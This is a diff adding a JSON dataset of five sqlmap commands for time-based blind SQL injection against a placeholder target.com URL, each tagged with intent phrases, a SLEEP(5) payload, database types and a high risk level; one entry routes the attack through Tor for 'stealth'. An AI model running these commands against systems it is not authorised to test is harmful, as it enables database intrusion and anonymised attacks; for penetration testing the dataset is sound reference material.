@@ -1,0 +1,73 @@
+[
+  {
+    "tool": "sqlmap",
+    "category": "time_based",
+    "description": "Perform time-based blind SQL injection testing",
+    "command": "sqlmap -u \"http://target.com/item.php?id=1\" --technique=T",
+    "intent": [
+      "time based blind sqli",
+      "delay injection",
+      "blind timing attack"
+    ],
+    "technique": "time-based",
+    "payload": "SLEEP(5)",
+    "dbms": [
+      "MySQL",
+      "PostgreSQL",
+      "MSSQL"
+    ],
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "time_based",
+    "description": "Set custom delay seconds during time-based testing",
+    "command": "sqlmap -u \"http://target.com/item.php?id=1\" --technique=T --time-sec=10",
+    "intent": [
+      "custom delay injection",
+      "slow response testing",
+      "timing analysis"
+    ],
+    "technique": "time-based",
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "time_based",
+    "description": "Time-based injection with Tor anonymization",
+    "command": "sqlmap --tor --check-tor -u \"http://target.com/item.php?id=1\" --technique=T",
+    "intent": [
+      "anonymous testing",
+      "tor injection",
+      "stealth timing attack"
+    ],
+    "technique": "time-based",
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "time_based",
+    "description": "Time-based testing using request file",
+    "command": "sqlmap -r request.txt --technique=T",
+    "intent": [
+      "raw request timing attack",
+      "advanced blind testing",
+      "request replay injection"
+    ],
+    "technique": "time-based",
+    "risk_level": "high"
+  },
+  {
+    "tool": "sqlmap",
+    "category": "time_based",
+    "description": "Time-based SQL injection with increased retries",
+    "command": "sqlmap -u \"http://target.com/item.php?id=1\" --technique=T --retries=5",
+    "intent": [
+      "unstable target testing",
+      "retry timing attack",
+      "robust blind injection"
+    ],
+    "technique": "time-based",
+    "risk_level": "high"
+  }
+]
